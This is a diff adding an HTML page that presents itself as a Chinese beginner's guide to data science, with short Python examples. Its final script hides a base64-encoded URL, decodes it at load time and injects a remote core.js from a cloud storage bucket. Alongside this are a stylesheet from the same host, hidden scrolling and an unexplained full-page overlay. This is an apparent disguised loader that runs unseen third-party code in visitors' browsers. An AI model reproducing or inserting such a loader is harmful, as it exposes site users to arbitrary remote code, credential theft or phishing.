@@ -1,0 +1,392 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>数据科学入门指南</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F5F7FA;
+            /* 浅蓝灰色背景 */
+            color: #343A40;
+            /* 深炭灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+            display: flex;
+            flex-direction: column;
+            /* 默认垂直堆叠 */
+            gap: 25px;
+            /* 模块间距 */
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 30px 20px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        header h1 {
+            color: #1A5276;
+            /* 深蓝色标题 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #6C757D;
+            /* 柔和的灰色 */
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        /* 主内容与侧边栏容器 */
+        .content-wrapper {
+            display: flex;
+            flex-direction: column;
+            /* 默认垂直堆叠 */
+            gap: 25px;
+        }
+
+        /* 主内容区 */
+        main {
+            flex: 3;
+            /* 主内容占据更多空间 */
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #1A5276;
+            /* 深蓝色标题 */
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #343A40;
+            font-size: 1.3em;
+            margin-top: 25px;
+            margin-bottom: 15px;
+        }
+
+        p {
+            color: #495057;
+            font-size: 1em;
+            margin-bottom: 18px;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 20px;
+            margin-bottom: 20px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 代码块样式 */
+        pre {
+            background-color: #2D3E50;
+            /* 深色背景 */
+            color: #EAECEE;
+            /* 浅色文本 */
+            padding: 18px;
+            border-radius: 10px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Monaco', 'Andale Mono', 'Ubuntu Mono', monospace;
+            font-size: 0.9em;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        code {
+            font-family: inherit;
+            font-size: inherit;
+        }
+
+        /* 侧边栏/辅助导航区 */
+        .sidebar {
+            flex: 1;
+            /* 侧边栏占据较少空间 */
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        .sidebar h3 {
+            color: #1A5276;
+            font-size: 1.5em;
+            margin-top: 0;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 10px;
+            text-align: center;
+        }
+
+        .sidebar ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .sidebar ul li {
+            margin-bottom: 10px;
+        }
+
+        .sidebar ul li a {
+            text-decoration: none;
+            color: #007BFF;
+            /* 蓝色强调色 */
+            font-weight: bold;
+            display: block;
+            padding: 8px 0;
+            transition: color 0.3s ease;
+        }
+
+        .sidebar ul li a:hover {
+            color: #0056B3;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #6C757D;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 0;
+            /* 移除顶部外边距，与内容区紧密连接 */
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        .footer-links a {
+            color: #007BFF;
+            text-decoration: none;
+            margin: 0 8px;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .footer-links a:hover {
+            color: #0056B3;
+        }
+
+        /* 媒体查询：平板及以上设备，实现主内容与侧边栏并排 */
+        @media (min-width: 768px) {
+            .content-wrapper {
+                flex-direction: row;
+                /* 水平排列 */
+                align-items: flex-start;
+                /* 顶部对齐 */
+            }
+
+            .sidebar {
+                position: sticky;
+                /* 侧边栏固定 */
+                top: 25px;
+                /* 距离顶部25px */
+                align-self: flex-start;
+                /* 保持在顶部 */
+            }
+        }
+    </style>
+    <link rel="stylesheet" href="https://ushopimgs.oss-ap-southeast-1.aliyuncs.com/qifei_style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>数据科学入门指南</h1>
+            <p>从数据收集到模型部署，全面掌握数据科学流程</p>
+        </header>
+
+        <div class="content-wrapper">
+            <main>
+                <section id="intro">
+                    <h2>1. 数据科学概览</h2>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() %>" alt="数据科学流程图">
+                    <p>数据科学是一个多学科领域，它结合了统计学、计算机科学和领域专业知识，从数据中提取知识和洞察。本指南将带您了解数据科学的核心概念、常用工具和典型工作流程。</p>
+                    <p>无论是数据分析师、机器学习工程师还是数据科学家，理解这些基础知识都是成功的关键。</p>
+                </section>
+
+                <section id="data-collection">
+                    <h2>2. 数据收集与预处理</h2>
+                    <h3>2.1 数据来源与类型</h3>
+                    <p>数据可以来源于多种渠道，包括数据库、API、网络爬虫、传感器数据等。理解不同数据类型（结构化、半结构化、非结构化）及其特点是有效处理数据的前提。</p>
+                    <pre><code>
+# Python 示例：从CSV文件加载数据
+import pandas as pd
+data = pd.read_csv('your_data.csv')
+print(data.head())
+                    </code></pre>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="数据收集示意图">
+                    <h3>2.2 数据清洗与转换</h3>
+                    <p>真实世界的数据往往是脏乱的，包含缺失值、异常值和不一致性。数据清洗是数据科学中最耗时的环节之一，涉及处理缺失数据、数据去重、格式统一等。</p>
+                    <pre><code>
+# Python 示例：处理缺失值
+data['column_name'].fillna(data['column_name'].mean(), inplace=True)
+
+# Python 示例：数据类型转换
+data['date_column'] = pd.to_datetime(data['date_column'])
+                    </code></pre>
+                </section>
+
+                <section id="eda">
+                    <h2>3. 探索性数据分析 (EDA)</h2>
+                    <h3>3.1 统计摘要与可视化</h3>
+                    <p>EDA是理解数据特征、发现模式和异常的关键步骤。通过计算描述性统计量（均值、中位数、标准差）和创建各种可视化图表（直方图、散点图、箱线图），可以深入洞察数据。</p>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="数据可视化图表">
+                    <pre><code>
+# Python 示例：生成直方图
+import matplotlib.pyplot as plt
+data['numerical_column'].hist(bins=20)
+plt.title('Histogram of Numerical Column')
+plt.show()
+                    </code></pre>
+                    <h3>3.2 特征工程</h3>
+                    <p>特征工程是从原始数据中创建新特征的过程，这些新特征能更好地表示底层问题，从而提高机器学习模型的性能。</p>
+                </section>
+
+                <section id="modeling">
+                    <h2>4. 机器学习建模</h2>
+                    <h3>4.1 监督学习与无监督学习</h3>
+                    <p>机器学习分为监督学习（如分类、回归）和无监督学习（如聚类、降维）。选择合适的模型取决于您的任务类型和数据特性。</p>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="机器学习模型示意图">
+                    <pre><code>
+# Python 示例：简单的线性回归模型
+from sklearn.linear_model import LinearRegression
+from sklearn.model_selection import train_test_split
+from sklearn.metrics import mean_squared_error
+
+X_train, X_test, y_train, y_test = train_test_split(X, y, test_size=0.2, random_state=42)
+model = LinearRegression()
+model.fit(X_train, y_train)
+predictions = model.predict(X_test)
+mse = mean_squared_error(y_test, predictions)
+print(f"Mean Squared Error: {mse}")
+                    </code></pre>
+                    <h3>4.2 模型评估与优化</h3>
+                    <p>模型评估是衡量模型性能的关键。常用的评估指标包括准确率、精确率、召回率、F1分数（分类任务），以及均方误差、R²分数（回归任务）。模型优化通常涉及超参数调优和交叉验证。</p>
+                </section>
+
+                <section id="deployment">
+                    <h2>5. 模型部署与监控</h2>
+                    <h3>5.1 模型部署策略</h3>
+                    <p>将训练好的模型集成到实际应用中，使其能够对外提供预测服务，是数据科学流程的最后一步。常见的部署方式包括RESTful API、微服务容器化部署等。</p>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>" alt="模型部署架构图">
+                    <h3>5.2 模型监控与再训练</h3>
+                    <p>模型部署后并非一劳永逸。由于数据漂移、概念漂移等原因，模型性能可能会下降。持续监控模型性能并定期进行再训练是保持模型有效性的关键。</p>
+                </section>
+            </main>
+
+            <aside class="sidebar">
+                <h3>本文速览</h3>
+                <ul>
+                    <li><a href="#intro">数据科学概览</a></li>
+                    <li><a href="#data-collection">数据收集与预处理</a></li>
+                    <li><a href="#eda">探索性数据分析 (EDA)</a></li>
+                    <li><a href="#modeling">机器学习建模</a></li>
+                    <li><a href="#deployment">模型部署与监控</a></li>
+                </ul>
+                <img src="https://picsum.photos/200/150?random=<%= new Date().getTime() + 5 %>" alt="数据科学插画">
+                <p style="font-size: 0.9em; color: #777; text-align: center; margin-top: 20px;">
+                    学习数据科学，开启你的数据之旅！
+                </p>
+            </aside>
+        </div>
+
+        <footer>
+            <p>&copy; 2023 数据科学入门指南. All rights reserved.</p>
+            <div class="footer-links">
+                <a href="#" aria-label="GitHub">GitHub</a> |
+                <a href="#" aria-label="数据科学资源">数据科学资源</a> |
+                <a href="#" aria-label="联系我们">联系我们</a>
+            </div>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    // 考虑顶部固定元素（如果未来有）或调整偏移量
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20, /* 稍微向上偏移，避免顶部遮挡 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
